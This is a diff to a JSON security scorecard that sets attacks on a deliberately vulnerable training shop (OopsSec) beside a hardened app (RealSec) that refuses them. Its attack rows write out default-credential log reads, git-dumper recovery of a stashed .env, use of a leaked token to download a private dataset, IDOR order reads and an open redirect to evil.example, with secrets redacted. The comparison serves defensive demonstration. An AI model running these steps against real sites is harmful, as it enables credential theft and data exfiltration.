@@ -10,12 +10,12 @@
     "writeup": 2,
     "inspection": 3,
     "accessControl": 10,
-    "totalCells": 116,
-    "totalShots": 230,
+    "totalCells": 117,
+    "totalShots": 250,
     "siemShown": 1,
     "siemScreenshot": 1,
     "loggingGaps": 32,
-    "loggingGapsWorthLogging": 9,
+    "loggingGapsWorthLogging": 10,
     "snippetShown": 33,
     "snippetFiles": [
       ".npmrc",
@@ -36,6 +36,7 @@
       "convex/stream.ts",
       "convex/suppliers.ts",
       "convex/support.ts",
+      "convex/users.ts",
       "convex/wishlists.ts",
       "docs/parity/DEVIATIONS.md",
       "package.json",
@@ -62,6 +63,7 @@
       "convex/stream.ts",
       "convex/suppliers.ts",
       "convex/support.ts",
+      "convex/users.ts",
       "convex/wishlists.ts",
       "packages/secure-vibe-runtime/src/convex/securityLogger.ts",
       "packages/secure-vibe-runtime/src/csrf.ts",
@@ -188,8 +190,8 @@
           "file": "scripts/parity/capture-scorecard-exploits.mjs",
           "code": "ROWS[1] = async (H) => {\n  await H.ossPage(\"oss-legit\", \"owner\", { role: \"Shopper loads checkout\", verdict: \"succeeds\", note: \"A normal shopper opens /checkout and pays — the feature works.\", url: \"/checkout\", wait: 1800 });\n  await H.oss(\"oss-attack\", \"owner\", {\n    role: \"Anyone inspects the shipped bundle\",\n    verdict: \"ALSO exposed — secret inlined in client JS\",\n    note: \"NEXT_PUBLIC_PAYMENT_SECRET is build-inlined into the client bundle and sent as the X-Payment-Auth header on POST /api/orders; it base64-decodes to a flag. No login or special access is needed — every visitor downloads it.\",\n    method: \"GET\",\n    path: \"/checkout\",\n    ui: {\n      steps: [\n        { goto: \"/checkout\", caption: \"1. Load /checkout as an ordinary shopper — no privileges needed.\", wait: 1800 },\n        { act: bundleSearchAct(), caption: \"2. DevTools → Sources: a global search finds the payment secret inlined in a /_next/static/chunks script (shown redacted). The same value rides on every POST /api/orders as X-Payment-Auth and base64-decodes to a flag.\", wait: 500 },\n      ],\n    },\n  });\n  await H.rsPage(\"rs-legit\", \"anon\", { role: \"Any visitor loads /checkout\", verdict: \"works — no secret in the bundle\", note: \"RealSec reads secrets at runtime via lib/secrets.ts; no secret or flag is inlined into the client JS (NEXT_PUBLIC_* holds only the Clerk/Convex public keys).\", url: \"/checkout\", wait: 1500 });\n  await H.rsPage(\"rs-attack\", \"anon\", {\n    role: \"Same bundle search on RealSec\",\n    verdict: \"nothing to find — no inlined secret\",\n    note: \"The identical Sources global-search over RealSec's client bundle returns no match: secrets stay server-side (lib/secrets.ts) and never reach NEXT_PUBLIC_* or the shipped JS. Inspection row — the evidence is the built bundle.\",\n    steps: [\n      { goto: \"/checkout\", caption: \"1. Load RealSec /checkout and open the same client bundle.\", wait: 1500 },\n      { act: bundleSearchAct(), caption: \"2. DevTools → Sources: the same global search returns 0 matches — no secret or flag is inlined into any client chunk.\", wait: 500 },\n    ],\n  });\n};",
           "lang": "js",
-          "lineStart": 932,
-          "lineEnd": 957,
+          "lineStart": 953,
+          "lineEnd": 978,
           "redacted": false
         }
       ],
@@ -328,8 +330,8 @@
           "file": "scripts/parity/capture-scorecard-exploits.mjs",
           "code": "ROWS[2] = async (H) => {\n  await H.oss(\"oss-legit\", \"owner\", { role: \"User exports valid fields\", verdict: \"succeeds\", note: \"A normal export returns the user's own allow-listed fields.\", method: \"POST\", path: \"/api/user/export\", contentType: JSON_CT, body: { format: \"json\", fields: [\"email\"] }, ui: { steps: [\n    { goto: \"/profile\", wait: 1600, caption: \"1. /profile hosts the Data Export feature (tabs: Profile / Privacy / Data Export / Support Access) — a format dropdown and field checkboxes.\" },\n    { request: true, caption: \"2. A normal export with a valid field returns just the user's own data.\" },\n  ] } });\n  await H.oss(\"oss-attack\", \"owner\", { role: \"User requests an unknown field\", verdict: \"ALSO leaks — systemDiagnostics in the error\", note: \"An unknown field name triggers a verbose HTTP 400 whose debug.systemDiagnostics (nodeVersion, environment, database, featureFlags) dumps internal diagnostics to the client — including the flag.\", method: \"POST\", path: \"/api/user/export\", contentType: JSON_CT, body: { format: \"json\", fields: [\"not_a_real_field\"] }, ui: { steps: [\n    { goto: \"/profile\", wait: 1500, caption: \"1. The UI offers only fixed checkboxes — so the attacker calls POST /api/user/export directly with a field name the form never sends.\" },\n    { request: true, caption: \"2. The unknown field returns HTTP 400 with debug.systemDiagnostics (nodeVersion, environment, database.version, featureFlags) — internal diagnostics leaked to the client (flag masked).\" },\n  ] } });\n  await H.cx(\"rs-legit\", \"alice\", { role: \"Owner (alice)\", verdict: \"allowed — positive control\", note: \"profile.exportData (convex/profile.ts:64) returns only allow-listed fields of the caller's own data.\", kind: \"query\", path: \"profile:exportData\", args: { format: \"json\", fields: [\"email\", \"displayName\"] }, ui: { url: \"/profile\", wait: 1600 } });\n  await H.cx(\"rs-attack\", \"alice\", { role: \"Owner requests forbidden fields\", verdict: 'refused — \"Invalid field names\"', note: \"Unknown/__proto__ fields are rejected with a generic message; no diagnostics are leaked.\", kind: \"query\", path: \"profile:exportData\", args: { format: \"json\", fields: [\"__proto__\", \"password\"] } });\n};",
           "lang": "js",
-          "lineStart": 960,
-          "lineEnd": 971,
+          "lineStart": 981,
+          "lineEnd": 992,
           "redacted": false
         }
       ],
@@ -352,14 +354,14 @@
       "name": "Plaintext password in logs (SIEM readback)",
       "category": "Sensitive data in logs",
       "accessControl": false,
-      "context": "OopsSec writes each login's plaintext password into app.log, which its unauthenticated monitoring endpoint streams back to anyone. An attacker who reads the logs harvests real credentials. RealSec never handles raw passwords (Clerk does sign-in) and its security log redacts sensitive fields before anything is written.",
+      "context": "OopsSec writes each login's plaintext password into app.log, which its unauthenticated monitoring endpoint streams back to anyone. An attacker who reads the logs harvests real credentials. RealSec does provide the log viewer, at the same /monitoring/siem path, but it is admin-only and its query returns a fixed allow-list of event fields with no credential field. Passwords never reach the app (Clerk does sign-in), so no log line can hold one; a search of the log for 'password' finds nothing.",
       "owasp": "A09:2021 Security Logging and Monitoring Failures",
       "cwe": "CWE-532",
       "rsClass": "control",
       "rsResult": "Blocked — control refused the attack",
       "ossSummary": "ALSO succeeds — passwords logged in clear",
       "rsSummary": "refused — no backdoor route",
-      "control": "No app password handling (Clerk); security-log redaction (secure-vibe-runtime).",
+      "control": "Admin-only log viewer whose query returns a fixed field allow-list (security.listSecurityEvents); passwords never reach the app (Clerk sign-in), and the security logger sanitises user fields and caps sizes (secure-vibe-runtime).",
       "test": "scripts/attacks/03-plaintext-password-in-logs.test.mjs",
       "writeup": "https://koadt.github.io/oss-oopssec-store/posts/plaintext-password-in-logs",
       "cells": [
@@ -406,19 +408,31 @@
         {
           "slot": "rs-legit",
           "site": "RealSec",
-          "role": "Admin (admin@example.com)",
+          "role": "Admin (admin@example.com) reads the security log",
           "verdict": "allowed — positive control",
-          "note": "Admin log/analytics views are admin-only Convex queries (analytics.adminStats); the security logger never records passwords in plaintext.",
-          "curl": "curl -i -X POST \"$REALSEC_CONVEX/api/query\" \\\n  -H 'content-type: application/json' \\\n  -H 'authorization: Bearer $CLERK_TOKEN' \\\n  --data-raw '{\"path\":\"analytics:adminStats\",\"args\":{},\"format\":\"json\"}'",
-          "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"success\",\"value\":{\"stats\":{\"totalVisits\":2951.0,\"uniqueVisitors\":12.0},\"topIps\":[{\"count\":2909.0,\"ip\":\"[ip redacted]\"},{\"count\":21.0,\"ip\":\"[ip redacted]\"},{\"count\":6.0,\"ip\":\"[ip redacted]\"},{\"count\":4.0,\"ip\":\"[ip redacted]\"},{\"count\":3.0,\"ip\":\"[ip redacted]\"},{\"count\":2.0,\"ip\":\"[ip redacted]\"},{\"count\":1.0,\"ip\":\"[ip redacted]\"},{\"count\":1.0,\"ip\":\"[ip redacted]\"},{\"count\":1.0,\"ip\":\"[ip redacted]\"},{\"count\":1.0,\"ip\":\"[ip redacted]\"}],\"visits\":[{\"createdAt\":\"2026-12-20T21:51:29.926Z\",\"id\":\"m57987j2eggt7k4f1v8ghvcr158mf0za\",\"ip\":\"[ip redacted]\",\"path\":\"/\",\"userAgent\":\"[user-agent redacted]\"},{\"createdAt\":\"2026-12-20T21:51:29.836Z\",\"id\":\"m5703ew1z2g78398fac7531j7x8mf1jz\",\"ip\":\"[ip redacted]\",\"path\":\"/\",\"userAgent\":\"[user-agent redacted]",
+          "note": "The log viewer is ported at /monitoring/siem, backed by security.listSecurityEvents (admin-only, checked server-side). Its returns validator is a fixed field allow-list with no credential field, and the app never receives a password (sign-in is Clerk), so no log line can hold one.",
+          "curl": "curl -i -X POST \"$REALSEC_CONVEX/api/query\" \\\n  -H 'content-type: application/json' \\\n  -H 'authorization: Bearer $CLERK_TOKEN' \\\n  --data-raw '{\"path\":\"security:listSecurityEvents\",\"args\":{\"paginationOpts\":{\"numItems\":3,\"cursor\":null}},\"format\":\"json\"}'",
+          "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"success\",\"value\":{\"continueCursor\":\"[hash redacted]\",\"isDone\":false,\"page\":[{\"_creationTime\":1797811192700.436,\"_id\":\"jd75p6ycedezyk9ef2x5x9khmn8memcx\",\"eventType\":\"csrf_validation_failed\",\"isRead\":false,\"metadata\":{\"endpoint\":\"/api/tracking\",\"errorMessage\":\"CSRF token mismatch or not valid for this session\",\"ipAddress\":\"[ip redacted]\",\"origin\":\"$LOCAL_ORIGIN\"},\"severity\":\"critical\",\"timestamp\":1797811192700.0,\"userEmail\":\"N/A\",\"userName\":\"Anonymous\"},{\"_creationTime\":1797810945618.537,\"_id\":\"jd7ecdftsp4h1hnxqt56bkxfg58me8yr\",\"eventType\":\"csrf_validation_failed\",\"isRead\":false,\"metadata\":{\"endpoint\":\"/api/tracking\",\"errorMessage\":\"CSRF token mismat\n…truncated",
           "shots": [
             {
               "src": "/security/scorecard/03-rs-legit-1.jpg",
-              "caption": "The request that drives this step, in a DevTools/Burp-style view."
+              "caption": "1. RealSec provides the log viewer: /monitoring/siem, signed in as the admin, lists the structured security events the app's controls recorded."
             },
             {
               "src": "/security/scorecard/03-rs-legit-2.jpg",
-              "caption": "The resulting page the actor lands on."
+              "caption": "2. The query behind it, security:listSecurityEvents (admin-only). Every event carries only its returns-validator fields: type, severity, endpoint, error, IP, masked user fields. There is no password field."
+            },
+            {
+              "src": "/security/scorecard/03-rs-legit-3.jpg",
+              "caption": "3. Search the newest 200 log events for 'password', as the OopsSec attacker does: 0 matches. There is nothing to harvest."
+            },
+            {
+              "src": "/security/scorecard/03-rs-legit-4.jpg",
+              "caption": "4. The other admin log, visit analytics (analytics:adminStats), is admin-only too. It holds paths, IPs (masked here) and user agents, never credentials."
+            },
+            {
+              "src": "/security/scorecard/03-rs-legit-5.jpg",
+              "caption": "5. The admin analytics page that query drives."
             }
           ],
           "uiView": true
@@ -428,13 +442,25 @@
           "site": "RealSec",
           "role": "Anon with hardcoded root:admin",
           "verdict": "refused — no backdoor route",
-          "note": "There is no hardcoded-credential logs API; the SIEM page is admin-gated. The probe hits a route that does not exist (404).",
+          "note": "There is no raw-log API and no default credential (404). The real log viewer sends anonymous callers to sign-in, and a signed-in non-admin's read of its query is refused server-side. OopsSec's leak source, an app login route that receives the password, does not exist.",
           "curl": "curl -i -X GET \"$REALSEC/api/monitoring/logs?search=password\" \\\n  -H 'authorization: Basic <redacted>'",
           "output": "HTTP 404 Not Found\ncontent-type: text/html; charset=utf-8\n\n[HTML 404 document — rendered page, see screenshot]",
           "shots": [
             {
               "src": "/security/scorecard/03-rs-attack-1.jpg",
-              "caption": "The request and its response (DevTools view) — this API-level leg renders no page of its own."
+              "caption": "1. The OopsSec move, the raw-log API with the default root:admin credentials, returns 404: RealSec has no raw-log API and no default credentials."
+            },
+            {
+              "src": "/security/scorecard/03-rs-attack-2.jpg",
+              "caption": "2. The real log viewer, /monitoring/siem, sends an anonymous caller to sign-in before it renders."
+            },
+            {
+              "src": "/security/scorecard/03-rs-attack-3.jpg",
+              "caption": "3. Signed in as a non-admin (mallory), the query behind the viewer is refused server-side: Admin access required."
+            },
+            {
+              "src": "/security/scorecard/03-rs-attack-4.jpg",
+              "caption": "4. OopsSec's leak source, an app login route that receives and logs the password, does not exist (404). RealSec sign-in sends the password from the browser straight to Clerk."
             }
           ],
           "uiView": true
@@ -462,10 +488,10 @@
         {
           "kind": "evidence",
           "file": "scripts/parity/capture-scorecard-exploits.mjs",
-          "code": "ROWS[3] = async (H) => {\n  await H.oss(\"oss-legit\", \"anon\", { role: \"SIEM admin reads logs\", verdict: \"succeeds\", note: \"The internal SIEM console reads the log view.\", method: \"GET\", path: \"/api/monitoring/logs?search=password&limit=40\", cookies: [{ name: \"siem_session\", value: \"authenticated\" }], ui: { steps: [\n    { goto: \"/monitoring/siem\", wait: 1600, caption: \"1. An unlinked /monitoring/siem console (found by directory brute-force) — an internal log viewer.\" },\n    { request: true, caption: \"2. With a valid SIEM session the logs view returns entries.\" },\n  ] } });\n  await H.oss(\"oss-attack\", \"anon\", { role: \"Default creds root:admin → plaintext passwords\", verdict: \"ALSO succeeds — passwords logged in clear\", note: \"The SIEM console accepts hardcoded default credentials (root:admin). The auth logger writes every login attempt WITH the plaintext password (and the flag) into the log table.\", method: \"GET\", path: \"/api/monitoring/logs?search=password&limit=40\", headers: { authorization: \"Basic \" + Buffer.from(\"root:admin\").toString(\"base64\") }, ui: { steps: [\n    { goto: \"/monitoring/siem\", wait: 1500, caption: \"1. The SIEM console login — the writeup's default-credential table lists root:admin, which works.\" },\n    { request: true, caption: \"2. Searching the logs for 'password' returns [auth] lines carrying the plaintext login password and the flag (both masked here).\" },\n  ] } });\n  await H.cx(\"rs-legit\", \"admin\", { role: \"Admin (admin@example.com)\", verdict: \"allowed — positive control\", note: \"Admin log/analytics views are admin-only Convex queries (analytics.adminStats); the security logger never records passwords in plaintext.\", kind: \"query\", path: \"analytics:adminStats\", args: {}, ui: { url: \"/admin/analytics\", wait: 1800 } });\n  await H.rsRoute(\"rs-attack\", \"anon\", { role: \"Anon with hardcoded root:admin\", verdict: \"refused — no backdoor route\", note: \"There is no hardcoded-credential logs API; the SIEM page is admin-gated. The probe hits a route that does not exist (404).\", method: \"GET\", path: \"/api/monitoring/logs?search=password\", headers: { authorization: \"Basic \" + Buffer.from(\"root:admin\").toString(\"base64\") } });\n};",
+          "code": "ROWS[3] = async (H) => {\n  await H.oss(\"oss-legit\", \"anon\", { role: \"SIEM admin reads logs\", verdict: \"succeeds\", note: \"The internal SIEM console reads the log view.\", method: \"GET\", path: \"/api/monitoring/logs?search=password&limit=40\", cookies: [{ name: \"siem_session\", value: \"authenticated\" }], ui: { steps: [\n    { goto: \"/monitoring/siem\", wait: 1600, caption: \"1. An unlinked /monitoring/siem console (found by directory brute-force) — an internal log viewer.\" },\n    { request: true, caption: \"2. With a valid SIEM session the logs view returns entries.\" },\n  ] } });\n  await H.oss(\"oss-attack\", \"anon\", { role: \"Default creds root:admin → plaintext passwords\", verdict: \"ALSO succeeds — passwords logged in clear\", note: \"The SIEM console accepts hardcoded default credentials (root:admin). The auth logger writes every login attempt WITH the plaintext password (and the flag) into the log table.\", method: \"GET\", path: \"/api/monitoring/logs?search=password&limit=40\", headers: { authorization: \"Basic \" + Buffer.from(\"root:admin\").toString(\"base64\") }, ui: { steps: [\n    { goto: \"/monitoring/siem\", wait: 1500, caption: \"1. The SIEM console login — the writeup's default-credential table lists root:admin, which works.\" },\n    { request: true, caption: \"2. Searching the logs for 'password' returns [auth] lines carrying the plaintext login password and the flag (both masked here).\" },\n  ] } });\n  // RealSec DOES ship the log viewer, at the same path: /monitoring/siem over the\n  // admin-only security.listSecurityEvents query. What the OopsSec attacker\n  // harvests is simply never in it: passwords go from the browser to Clerk, and\n  // the query's returns validator is a fixed field allow-list.\n  const LOG_PAGE = { paginationOpts: { numItems: 3, cursor: null } };\n  await H.cx(\"rs-legit\", \"admin\", { role: \"Admin (admin@example.com) reads the security log\", verdict: \"allowed — positive control\", note: \"The log viewer is ported at /monitoring/siem, backed by security.listSecurityEvents (admin-only, checked server-side). Its returns validator is a fixed field allow-list with no credential field, and the app never receives a password (sign-in is Clerk), so no log line can hold one.\", kind: \"query\", path: \"security:listSecurityEvents\", args: LOG_PAGE, ui: { steps: [\n    { goto: \"/monitoring/siem\", wait: 2600, maxHeight: 1400, caption: \"1. RealSec provides the log viewer: /monitoring/siem, signed in as the admin, lists the structured security events the app's controls recorded.\" },\n    { request: true, caption: \"2. The query behind it, security:listSecurityEvents (admin-only). Every event carries only its returns-validator fields: type, severity, endpoint, error, IP, masked user fields. There is no password field.\" },\n    { act: logSearchAct(\"admin\", \"password\"), caption: \"3. Search the newest 200 log events for 'password', as the OopsSec attacker does: 0 matches. There is nothing to harvest.\" },\n    { act: rsConvexAct(\"admin\", { kind: \"query\", path: \"analytics:adminStats\", args: {} }), caption: \"4. The other admin log, visit analytics (analytics:adminStats), is admin-only too. It holds paths, IPs (masked here) and user agents, never credentials.\" },\n    { goto: \"/admin/analytics\", wait: 1800, caption: \"5. The admin analytics page that query drives.\" },\n  ] } });\n  await H.rsRoute(\"rs-attack\", \"anon\", { role: \"Anon with hardcoded root:admin\", verdict: \"refused — no backdoor route\", note: \"There is no raw-log API and no default credential (404). The real log viewer sends anonymous callers to sign-in, and a signed-in non-admin's read of its query is refused server-side. OopsSec's leak source, an app login route that receives the password, does not exist.\", method: \"GET\", path: \"/api/monitoring/logs?search=password\", headers: { authorization: \"Basic \" + Buffer.from(\"root:admin\").toString(\"base64\") }, ui: { steps: [\n    { request: true, caption: \"1. The OopsSec move, the raw-log API with the default root:admin credentials, returns 404: RealSec has no raw-log API and no default credentials.\" },\n    { goto: \"/monitoring/siem\", wait: 2200, caption: \"2. The real log viewer, /monitoring/siem, sends an anonymous caller to sign-in before it renders.\" },\n    { act: rsConvexAct(\"mallory\", { kind: \"query\", path: \"security:listSecurityEvents\", args: LOG_PAGE }), caption: \"3. Signed in as a non-admin (mallory), the query behind the viewer is refused server-side: Admin access required.\" },\n    { act: rsRouteAct(\"anon\", { method: \"POST\", path: \"/api/auth/login\", contentType: JSON_CT, body: {} }), caption: \"4. OopsSec's leak source, an app login route that receives and logs the password, does not exist (404). RealSec sign-in sends the password from the browser straight to Clerk.\" },\n  ] } });\n};",
           "lang": "js",
-          "lineStart": 974,
-          "lineEnd": 985,
+          "lineStart": 995,
+          "lineEnd": 1022,
           "redacted": false
         }
       ],
@@ -564,8 +590,8 @@
           "file": "scripts/parity/capture-scorecard-exploits.mjs",
           "code": "ROWS[4] = async (H) => {\n  await H.oss(\"oss-attack\", \"anon\", { role: \"Exposed .git → recover a stashed secret\", verdict: \"ALSO succeeds — repo + stashed .env recovered\", note: \"The dev server serves the working tree, so the whole .git directory is downloadable; git fsck recovers an unreachable WIP stash whose tree holds .env.production (flag).\", method: \"GET\", path: \"/.git/config\", ui: { steps: [\n    { goto: \"/\", wait: 1400, maxHeight: 1600, caption: \"1. Discovery: the storefront footer shows a 7-char build id — a hint the deployment is served from a live git working tree.\" },\n    { request: true, caption: \"2. Download: GET /.git/config returns 200 — the .git directory is exposed, so the whole repository can be cloned with git-dumper.\" },\n    { act: termAct(\"3. git fsck recovers an unreachable WIP stash; its tree holds .env.production — the flag is inside (masked).\",\n        \"git-dumper $OOPSSEC/ loot && cd loot\\ngit fsck --unreachable | grep commit\\n  # c4274c1 WIP on main: 982676c Configure production build\\ngit cat-file -p <stash-tree> | grep .env.production\\n  # 100644 blob f13df47… .env.production\\ngit cat-file -p f13df47…   # read .env.production\",\n        \"# .env.production (recovered from the stash)\\nNODE_ENV=production\\nPAYMENT_FLAG=OSS[ redacted ]\"),\n      wait: 400, caption: \"3. Inside: the stashed .env.production, recovered from the unreachable commit — the flag lives here (masked).\" },\n  ] } });\n  await H.rsRoute(\"rs-attack\", \"anon\", { role: \"Anyone\", verdict: \"refused — 404\", note: \"Next.js serves only defined routes and public/; there is no .git in the deployment, so nothing to download or recover. (Artifact row — no legit actor.)\", method: \"GET\", path: \"/.git/config\", ui: { steps: [\n    { request: true, caption: \"GET /.git/config on RealSec returns 404 — the repository is never served; there is no git tree to dump.\" },\n  ] } });\n};",
           "lang": "js",
-          "lineStart": 988,
-          "lineEnd": 1000,
+          "lineStart": 1025,
+          "lineEnd": 1037,
           "redacted": true
         }
       ],
@@ -664,8 +690,8 @@
           "file": "scripts/parity/capture-scorecard-exploits.mjs",
           "code": "ROWS[5] = async (H) => {\n  await H.oss(\"oss-attack\", \"anon\", { role: \"Exposed .mcp.json → token → dataset exfil\", verdict: \"ALSO succeeds — HF token served, dataset exfiltrated\", note: \"A committed .mcp.json ships a literal Hugging Face token; it reads a private dataset whose transcripts carry the flag.\", method: \"GET\", path: \"/.mcp.json\", ui: { steps: [\n    { request: true, caption: \"1. Download: GET /.mcp.json is served (200) — it hardcodes a literal HF_TOKEN instead of a ${HF_TOKEN} reference (token masked).\" },\n    { act: termAct(\"2. The leaked token authenticates and downloads the private support-transcripts dataset — a transcript carries the flag (masked).\",\n        'export HF_TOKEN=[redacted] -s $OOPSSEC/.mcp.json | jq -r \\'.mcpServers[\"support-evals\"].env.HF_TOKEN\\')\\nhf auth whoami --endpoint $OOPSSEC/hf-mirror\\nhf download oopssec-store/support-chat-transcripts --repo-type dataset --local-dir t\\ngrep -o \\'[flag redacted]]*}\\' t/data/train.jsonl',\n        \"whoami: vdessendre  (org: oopssec-store)\\nscope: dataset oopssec-store/support-chat-transcripts  repo.content.read\\ntrain.jsonl: conv_10271 → OSS[ redacted ]\"),\n      wait: 400, caption: \"2. Inside: the leaked token pulls the private dataset; a support transcript contains the flag (masked).\" },\n  ] } });\n  await H.rsRoute(\"rs-attack\", \"anon\", { role: \"Anyone\", verdict: \"refused — 404\", note: \"No credentialed MCP file ships in public/; there is no token to leak. (Artifact row — no legit actor.)\", method: \"GET\", path: \"/.mcp.json\", ui: { steps: [\n    { request: true, caption: \"GET /.mcp.json on RealSec returns 404 — no credentialed MCP config is served.\" },\n  ] } });\n};",
           "lang": "js",
-          "lineStart": 1003,
-          "lineEnd": 1014,
+          "lineStart": 1040,
+          "lineEnd": 1051,
           "redacted": true
         }
       ],
@@ -788,8 +814,8 @@
         "shown": true,
         "code": "// IDOR / BOLA defence: an order is readable only by its owner or an admin.\n// Anyone else gets the same `null` a missing order returns, so a guessed id\n// cannot even confirm the order exists (no enumeration oracle).\n/** Owner or admin may read an order; everyone else gets \"not found\". */\nasync function readableOrder(ctx: QueryCtx, user: Doc<\"users\">, orderNumber: string): Promise<Doc<\"orders\"> | null> {\n  const order = await orderByNumber(ctx, orderNumber);\n  if (!order) return null;\n  if (order.userId === user._id) return order;\n  if (await isCurrentUserAdmin(ctx)) return order;\n  return null;\n}",
         "file": "convex/orders.ts",
-        "lineStart": 174,
-        "lineEnd": 184,
+        "lineStart": 178,
+        "lineEnd": 188,
         "lang": "ts",
         "note": null
       },
@@ -808,8 +834,8 @@
           "file": "scripts/parity/capture-scorecard-exploits.mjs",
           "code": "ROWS[6] = async (H) => {\n  const ossOrd = await ossPlaceOrder(H, \"owner\");\n  const ossOrderUrl = `/order?id=${encodeURIComponent(ossOrd ?? \"ORD-001\")}`;\n  await H.oss(\"oss-legit\", \"owner\", { role: \"Owner reads their own order\", verdict: \"succeeds\", note: `The owner reads ${ossOrd ?? \"their order\"}.`, method: \"GET\", path: `/api/orders/${ossOrd ?? \"ORD-001\"}`, ui: { url: ossOrderUrl, wait: 2000 } });\n  await H.oss(\"oss-attack\", \"attacker\", { role: \"A different logged-in user reads it\", verdict: \"ALSO succeeds — IDOR\", note: \"Any logged-in user reads any order by id — no ownership check; the attacker's own Order Confirmation page renders the victim's order.\", method: \"GET\", path: `/api/orders/${ossOrd ?? \"ORD-001\"}`, ui: { url: ossOrderUrl, wait: 2000 } });\n  const ord = await rsPlaceOrder(H, \"alice\");\n  const rsOrderUrl = `/order?id=${encodeURIComponent(ord ?? \"ORD-001\")}`;\n  await H.cx(\"rs-legit\", \"alice\", { role: \"Owner (alice)\", verdict: \"allowed — positive control\", note: `orders.get (convex/orders.ts:172) returns the order only to its owner or an admin. alice reads her own ${ord ?? \"order\"}.`, kind: \"query\", path: \"orders:get\", args: { id: ord ?? \"ORD-001\" }, ui: { url: rsOrderUrl, wait: 1500 } });\n  await H.cx(\"rs-attack\", \"mallory\", { role: \"Attacker (mallory)\", verdict: \"refused — null (404-by-design)\", note: `mallory reads alice's ${ord ?? \"order\"}: null, the same blank a missing order returns (convex/orders.ts:177), so existence is not disclosed.`, kind: \"query\", path: \"orders:get\", args: { id: ord ?? \"ORD-001\" }, ui: { url: rsOrderUrl, wait: 1500 } });\n};",
           "lang": "js",
-          "lineStart": 781,
-          "lineEnd": 790,
+          "lineStart": 793,
+          "lineEnd": 802,
           "redacted": false
         }
       ],
@@ -832,14 +858,14 @@
       "name": "Open redirect (login bypass)",
       "category": "Open redirect",
       "accessControl": false,
-      "context": "OopsSec's login accepts a redirect parameter and sends you anywhere after sign-in, including to a privileged internal page that then trusts the gate cookie. An attacker uses it to reach internal pages or to send victims to a look-alike site. RealSec's safeRedirect allows only same-origin relative paths.",
+      "context": "OopsSec's login takes a redirect parameter and goes wherever it points after sign-in. That can send a victim to a look-alike site, and the writeup's own exploit uses a same-origin path: /internal/oauth/callback, a contrived 'OAuth callback' debug page with no real token exchange, which opens because login mints a cookie whenever a redirect is present. RealSec's safeRedirect honours only an allowlist of authorized post-login pages. Same-origin is required but not enough, so off-site, protocol-relative, backslash and unlisted internal paths all fall back to the default. RealSec needs no callback page of its own: Clerk runs the Google OAuth round-trip and its callback, and checks the return URL against its allowed redirect origins.",
       "owasp": "A01:2021 Broken Access Control",
       "cwe": "CWE-601",
       "rsClass": "control",
       "rsResult": "Blocked — control refused the attack",
       "ossSummary": "ALSO succeeds — off-site redirect + cookie-gated login bypass",
-      "rsSummary": "refused — stays same-origin, no internal page",
-      "control": "safeRedirect allows same-origin paths only (app/login/authShared.ts).",
+      "rsSummary": "refused — not an authorized destination, no internal page",
+      "control": "safeRedirect honours only allowlisted post-login pages (POST_LOGIN_DESTINATIONS, app/login/authShared.ts); same-origin alone is not enough, and Clerk checks the Google OAuth return against its allowed redirect origins.",
       "test": "scripts/attacks/07-open-redirect.test.mjs",
       "writeup": "https://koadt.github.io/oss-oopssec-store/posts/open-redirect-login-bypass",
       "cells": [
@@ -882,23 +908,23 @@
         {
           "slot": "rs-attack",
           "site": "RealSec",
-          "role": "Signed-in user given ?redirect=//evil",
-          "verdict": "refused — stays same-origin, no internal page",
-          "note": "RealSec has no /internal/oauth/callback and sets no redirect-scoped cookie; safeRedirect (app/login/authShared.ts) drops any off-site or javascript: target to the default, so the browser stays on RealSec.",
+          "role": "Signed-in user given ?redirect=https://evil.example",
+          "verdict": "refused — not an authorized destination, no internal page",
+          "note": "safeRedirect (app/login/authShared.ts) honours only an allowlist of authorized post-login pages (POST_LOGIN_DESTINATIONS). Same-origin is required but not enough: off-site, protocol-relative, backslash and javascript: targets are refused, and so are unlisted same-origin paths such as /internal/oauth/callback. RealSec has no such page and needs none, because Clerk runs the Google OAuth round-trip and its callback. No redirect ever mints a cookie.",
           "curl": "curl -i -X GET \"$REALSECundefined\" \\\n  -H 'cookie: $SESSION_COOKIE'",
           "output": "Rendered page undefined — see screenshot.",
           "shots": [
             {
               "src": "/security/scorecard/07-rs-attack-1.jpg",
-              "caption": "1. The same crafted off-site redirect link on RealSec, opened by a signed-in user."
+              "caption": "1. The same crafted off-site link (/login?redirect=https://evil.example/phish), opened on RealSec by a signed-in user."
             },
             {
               "src": "/security/scorecard/07-rs-attack-2.jpg",
-              "caption": "2. safeRedirect drops the off-site target: the browser stays on RealSec (banner shows same-origin), never evil.example."
+              "caption": "2. RealSec does not follow the parameter: the browser stays on RealSec (banner shows the same origin), never evil.example. After a sign-in, safeRedirect refuses it too, because only allowlisted post-login pages are honoured (see the attack test)."
             },
             {
               "src": "/security/scorecard/07-rs-attack-3.jpg",
-              "caption": "3. There is no /internal/oauth/callback on RealSec — the route 404s; no cookie-gated internal page exists to reach."
+              "caption": "3. There is no /internal/oauth/callback on RealSec. The route 404s, and safeRedirect would refuse it anyway, because a same-origin path that is not on the allowlist is not an authorized destination."
             }
           ],
           "uiView": true
@@ -906,10 +932,10 @@
       ],
       "controlSnippet": {
         "shown": true,
-        "code": "/**\n * Open-redirect guard for `?redirect=`. Only same-origin relative paths are\n * allowed: must start with a single \"/\", must not start with \"//\" or \"/\\\"\n * (protocol-relative / backslash tricks), and must not contain control\n * characters. Anything else is ignored.\n */\nexport function safeRedirect(value: string | null | undefined): string | null {\n  if (!value || typeof value !== \"string\") return null;\n  if (value.length > 2048) return null;\n  if (!value.startsWith(\"/\")) return null;\n  if (value.startsWith(\"//\") || value.startsWith(\"/\\\\\")) return null;\n  if (/[\\u0000-\\u001f\\u007f\\\\]/.test(value)) return null;\n  try {\n    const url = new URL(value, \"https://realsec.invalid\");\n    if (url.origin !== \"https://realsec.invalid\") return null;\n    return url.pathname + url.search + url.hash;\n  } catch {\n    return null;\n  }\n}",
